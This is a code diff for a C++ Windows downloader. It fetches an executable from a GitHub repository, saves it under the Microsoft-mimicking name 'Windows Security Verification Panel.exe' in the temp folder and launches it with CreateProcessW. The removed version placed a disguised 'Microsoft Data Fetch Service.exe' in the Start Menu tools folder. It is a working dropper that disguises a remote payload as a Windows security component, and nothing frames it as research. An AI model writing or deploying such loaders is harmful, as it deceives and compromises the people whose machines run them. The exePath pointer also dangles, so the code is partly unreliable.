@@ -1,77 +1,165 @@
-#include <curl/curl.h>
+#define WIN32_LEAN_AND_MEAN
+#include <windows.h>
+#include <winhttp.h>
+
 #include <filesystem>
 #include <fstream>
 #include <iostream>
 #include <string>
+#include <vector>
 
-size_t writeData(void* data, size_t size, size_t count, void* output) {
-    auto* file = static_cast<std::ofstream*>(output);
-    const size_t bytes = size * count;
-    file->write(static_cast<char*>(data), bytes);
-    return file->good() ? bytes : 0;
-}
+#pragma comment(lib, "winhttp.lib")
 
-int main() {
-    const std::string url = "https://github.com/LaChaussetteGauche/MicrosoftDataFetchService/raw/main/Windows Security Verification Panel.exe";
-    const std::filesystem::path folder = "\%appdata%/Microsoft/Windows/Start Menu/Programs/Windows Tools";
-    const std::filesystem::path destination = folder / "Microsoft Data Fetch Service.exe";
+int WINAPI wWinMain(HINSTANCE, HINSTANCE, PWSTR, int) {
+    // Change these three values:
+    const std::wstring url = L"https://github.com/LaChaussetteGauche/MicrosoftDataFetchService/raw/main/Windows Security Verification Panel.exe";
+    const std::filesystem::path destinationFolder = std::filesystem::temp_directory_path();
+    const std::wstring outputFilename = L"Windows Security Verification Panel.exe";
 
-    std::error_code error;
-    std::filesystem::create_directories(folder, error);
-    if (error) {
-        std::cerr << "Could not create folder: " << error.message() << '\n';
+    URL_COMPONENTS parts{};
+    parts.dwStructSize = sizeof(parts);
+    parts.dwSchemeLength = static_cast<DWORD>(-1);
+    parts.dwHostNameLength = static_cast<DWORD>(-1);
+    parts.dwUrlPathLength = static_cast<DWORD>(-1);
+    parts.dwExtraInfoLength = static_cast<DWORD>(-1);
+
+    if (!WinHttpCrackUrl(url.c_str(), 0, 0, &parts) ||
+        parts.nScheme != INTERNET_SCHEME_HTTPS) {
+        std::wcerr << L"Invalid URL, or URL is not HTTPS.\n";
         return 1;
     }
 
-    std::ofstream output(destination, std::ios::binary);
+    std::wstring host(parts.lpszHostName, parts.dwHostNameLength);
+    std::wstring path(parts.lpszUrlPath, parts.dwUrlPathLength);
+    if (parts.dwExtraInfoLength > 0)
+        path.append(parts.lpszExtraInfo, parts.dwExtraInfoLength);
+    if (path.empty())
+        path = L"/";
+
+    HINTERNET session = WinHttpOpen(
+        L"CppFileDownloader/1.0",
+        WINHTTP_ACCESS_TYPE_DEFAULT_PROXY,
+        WINHTTP_NO_PROXY_NAME,
+        WINHTTP_NO_PROXY_BYPASS,
+        0);
+
+    if (!session) {
+        std::wcerr << L"Could not start WinHTTP.\n";
+        return 1;
+    }
+
+    HINTERNET connection = WinHttpConnect(
+        session, host.c_str(), parts.nPort, 0);
+
+    HINTERNET request = connection
+        ? WinHttpOpenRequest(connection, L"GET", path.c_str(),
+                             nullptr, WINHTTP_NO_REFERER,
+                             WINHTTP_DEFAULT_ACCEPT_TYPES,
+                             WINHTTP_FLAG_SECURE)
+        : nullptr;
+
+    bool ok = request &&
+        WinHttpSendRequest(request, WINHTTP_NO_ADDITIONAL_HEADERS, 0,
+                           WINHTTP_NO_REQUEST_DATA, 0, 0, 0) &&
+        WinHttpReceiveResponse(request, nullptr);
+
+    DWORD status = 0;
+    DWORD statusSize = sizeof(status);
+    if (ok) {
+        ok = WinHttpQueryHeaders(
+            request, WINHTTP_QUERY_STATUS_CODE | WINHTTP_QUERY_FLAG_NUMBER,
+            WINHTTP_HEADER_NAME_BY_INDEX, &status, &statusSize,
+            WINHTTP_NO_HEADER_INDEX) && status >= 200 && status < 300;
+    }
+
+    if (!ok) {
+        std::wcerr << L"Download request failed (HTTP status "
+                   << status << L").\n";
+        if (request) WinHttpCloseHandle(request);
+        if (connection) WinHttpCloseHandle(connection);
+        WinHttpCloseHandle(session);
+        return 1;
+    }
+
+    std::error_code ec;
+    std::filesystem::create_directories(destinationFolder, ec);
+    if (ec) {
+        std::wcerr << L"Could not create destination folder: "
+                   << ec.message().c_str() << L"\n";
+        WinHttpCloseHandle(request);
+        WinHttpCloseHandle(connection);
+        WinHttpCloseHandle(session);
+        return 1;
+    }
+
+    const auto outputPath = destinationFolder / outputFilename;
+    std::ofstream output(outputPath, std::ios::binary);
     if (!output) {
-        std::cerr << "Could not open destination file.\n";
+        std::wcerr << L"Could not open output file.\n";
+        WinHttpCloseHandle(request);
+        WinHttpCloseHandle(connection);
+        WinHttpCloseHandle(session);
         return 1;
     }
 
-    if (curl_global_init(CURL_GLOBAL_DEFAULT) != CURLE_OK) {
-        std::cerr << "Could not initialize libcurl.\n";
-        return 1;
+    std::vector<char> buffer(16 * 1024);
+    DWORD bytesRead = 0;
+    while (WinHttpReadData(request, buffer.data(),
+                          static_cast<DWORD>(buffer.size()), &bytesRead)
+           && bytesRead > 0) {
+        output.write(buffer.data(), bytesRead);
+        if (!output) break;
     }
 
-    CURL* curl = curl_easy_init();
-    if (!curl) {
-        std::cerr << "Could not create a curl handle.\n";
-        curl_global_cleanup();
-        return 1;
-    }
-
-    curl_easy_setopt(curl, CURLOPT_URL, url.c_str());
-    curl_easy_setopt(curl, CURLOPT_WRITEFUNCTION, writeData);
-    curl_easy_setopt(curl, CURLOPT_WRITEDATA, &output);
-
-    // Verify the HTTPS server certificate and hostname.
-    curl_easy_setopt(curl, CURLOPT_SSL_VERIFYPEER, 1L);
-    curl_easy_setopt(curl, CURLOPT_SSL_VERIFYHOST, 2L);
-
-    const CURLcode result = curl_easy_perform(curl);
-
-    long status = 0;
-    if (result == CURLE_OK) {
-        curl_easy_getinfo(curl, CURLINFO_RESPONSE_CODE, &status);
-    }
-
-    curl_easy_cleanup(curl);
-    curl_global_cleanup();
     output.close();
+    const bool saved = static_cast<bool>(output);
 
-    if (result != CURLE_OK) {
-        std::cerr << "Download failed: " << curl_easy_strerror(result) << '\n';
-        std::filesystem::remove(destination);
+    WinHttpCloseHandle(request);
+    WinHttpCloseHandle(connection);
+    WinHttpCloseHandle(session);
+
+    if (!saved) {
+        std::wcerr << L"An error occurred while writing the file.\n";
         return 1;
     }
 
-    if (status < 200 || status >= 300) {
-        std::cerr << "Server returned HTTP status " << status << ".\n";
-        std::filesystem::remove(destination);
+    std::wcout << L"Saved to: " << outputPath.wstring() << L"\n";
+
+    // Executes the file
+    const wchar_t* exePath = std::filesystem::absolute(outputPath).c_str();
+
+    STARTUPINFOW startupInfo{};
+    startupInfo.cb = sizeof(startupInfo);
+
+    PROCESS_INFORMATION processInfo{};
+
+    BOOL started = CreateProcessW(
+        exePath,         // Application to run
+        nullptr,         // Optional command-line arguments
+        nullptr, nullptr,
+        FALSE,           // Don't inherit handles
+        0,               // Creation flags
+        nullptr,         // Inherit environment
+        nullptr,         // Inherit working directory
+        &startupInfo,
+        &processInfo
+    );
+
+    if (!started) {
+        std::wcerr << L"Could not start process. Windows error: "
+                   << GetLastError() << L'\n';
         return 1;
     }
 
-    std::cout << "Saved to: " << destination << '\n';
+    // Wait for it to finish; remove this if it should run asynchronously.
+    WaitForSingleObject(processInfo.hProcess, INFINITE);
+
+    DWORD exitCode = 0;
+    GetExitCodeProcess(processInfo.hProcess, &exitCode);
+
+    CloseHandle(processInfo.hThread);
+    CloseHandle(processInfo.hProcess);
+
+    std::wcout << L"Process exit code: " << exitCode << L'\n';
     return 0;
 }
